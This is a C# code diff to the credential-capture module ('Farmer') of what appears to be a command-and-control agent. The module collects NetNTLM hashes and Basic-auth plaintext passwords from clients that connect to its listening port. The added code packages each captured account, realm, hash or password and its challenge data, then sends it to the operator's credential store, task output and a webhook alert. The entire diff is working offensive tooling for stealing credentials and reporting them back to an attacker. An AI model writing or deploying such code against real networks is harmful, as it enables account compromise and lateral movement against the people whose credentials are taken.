@@ -1,4 +1,5 @@
 using System.Buffers.Binary;
+using System.Globalization;
 using System.Net;
 using System.Net.Security;
 using System.Net.Sockets;
@@ -6,6 +7,7 @@ using System.Security.Authentication;
 using System.Security.Cryptography;
 using System.Security.Cryptography.X509Certificates;
 using System.Text;
+using System.Text.Json;
 using System.Text.Json.Serialization;
 using Agent.Interfaces;
 using Agent.Models;
@@ -576,19 +578,131 @@ namespace Agent.Capture
                 }
             }
 
-            this.ReportEvent(new FarmerEventOutput
+            (string account, string realm) = capture is not null
+                ? (capture.User, capture.Realm)
+                : SplitUserAndRealm(user);
+
+            string eventName = capture is not null ? "hash_captured" : "credential_captured";
+            var eventOutput = new FarmerEventOutput
             {
-                Event = capture is not null ? "hash_captured" : "credential_captured",
+                Event = eventName,
                 Source = source,
-                User = capture?.User ?? user,
-                Realm = capture?.Realm,
+                User = capture is not null ? capture.User : account,
+                Realm = capture is not null ? capture.Realm : (string.IsNullOrEmpty(realm) ? null : realm),
                 Password = password,
                 Hash = capture?.Hash,
                 Challenge = capture?.Challenge,
                 ClientChallenge = string.IsNullOrEmpty(capture?.ClientChallenge) ? null : capture.ClientChallenge,
                 Timestamp = string.IsNullOrEmpty(capture?.Timestamp) ? null : capture.Timestamp,
+            };
+
+            string ndjsonLine = MessageManagerExtensions.NormalizeNdJsonLine(
+                JsonSerializer.Serialize(eventOutput, FarmerJsonContext.Default.FarmerEventOutput)) + "\n";
+
+            ReportedCredential credential = BuildReportedCredential(source, capture, account, realm, password);
+            ReportedAlert alert = BuildReportedAlert(source, capture is not null, eventName, account, realm);
+
+            this.messageManager.AddTaskResponse(new CaptureTaskResponse
+            {
+                task_id = this.task_id,
+                user_output = ndjsonLine,
+                completed = false,
+                status = string.Empty,
+                credentials = new List<ReportedCredential> { credential },
+                alerts = new List<ReportedAlert> { alert },
             });
         }
+
+        private ReportedCredential BuildReportedCredential(
+            string source,
+            NtlmCapture? capture,
+            string account,
+            string realm,
+            string? password)
+        {
+            bool isNtlm = capture is not null;
+            string kind = isNtlm ? "NetNTLM hash" : "Basic auth credential";
+            string comment = FormatCaptureComment(kind, source, ListeningPort);
+            string metadata = JsonSerializer.Serialize(
+                new CaptureMetadata
+                {
+                    Auth = isNtlm ? "ntlm" : "basic",
+                    Source = string.IsNullOrWhiteSpace(source) ? null : source,
+                    Port = ListeningPort,
+                    Challenge = isNtlm && !string.IsNullOrEmpty(capture!.Challenge) ? capture.Challenge : null,
+                    ClientChallenge = isNtlm && !string.IsNullOrEmpty(capture!.ClientChallenge) ? capture.ClientChallenge : null,
+                    Timestamp = isNtlm && !string.IsNullOrEmpty(capture!.Timestamp) ? capture.Timestamp : null,
+                },
+                CaptureTaskResponseJsonContext.Default.CaptureMetadata);
+
+            return new ReportedCredential
+            {
+                CredentialType = isNtlm ? "hash" : "plaintext",
+                Account = account,
+                Realm = realm,
+                Credential = isNtlm ? capture!.Hash : (password ?? string.Empty),
+                Comment = comment,
+                Metadata = metadata,
+            };
+        }
+
+        private ReportedAlert BuildReportedAlert(
+            string source,
+            bool isNtlm,
+            string eventName,
+            string account,
+            string realm)
+        {
+            string kind = isNtlm ? "NetNTLM hash" : "Basic auth credential";
+            string identity = FormatIdentity(account, realm);
+            string fromClause = string.IsNullOrWhiteSpace(source) ? string.Empty : $" from {source}";
+
+            return new ReportedAlert
+            {
+                Source = "farmer",
+                Level = "warning",
+                SendWebhook = true,
+                Alert = $"Farmer captured {kind} for {identity}{fromClause} on port {ListeningPort}",
+                WebhookAlert = new Dictionary<string, string>
+                {
+                    ["event"] = eventName,
+                    ["account"] = account,
+                    ["realm"] = realm,
+                    ["source"] = source,
+                    ["port"] = ListeningPort.ToString(CultureInfo.InvariantCulture),
+                },
+            };
+        }
+
+        private static (string Account, string Realm) SplitUserAndRealm(string? rawUser)
+        {
+            if (string.IsNullOrEmpty(rawUser))
+            {
+                return (string.Empty, string.Empty);
+            }
+
+            int slashIndex = rawUser.IndexOf('\\');
+            if (slashIndex > 0 && slashIndex < rawUser.Length - 1)
+            {
+                return (rawUser[(slashIndex + 1)..], rawUser[..slashIndex]);
+            }
+
+            int atIndex = rawUser.IndexOf('@');
+            if (atIndex > 0 && atIndex < rawUser.Length - 1)
+            {
+                return (rawUser[..atIndex], rawUser[(atIndex + 1)..]);
+            }
+
+            return (rawUser, string.Empty);
+        }
+
+        private static string FormatCaptureComment(string kind, string source, int port) =>
+            string.IsNullOrWhiteSpace(source)
+                ? $"Captured {kind} via farmer on port {port}"
+                : $"Captured {kind} via farmer from {source} on port {port}";
+
+        private static string FormatIdentity(string account, string realm) =>
+            string.IsNullOrEmpty(realm) ? account : $"{realm}\\{account}";
 
         protected void ReportEvent(FarmerEventOutput output)
         {
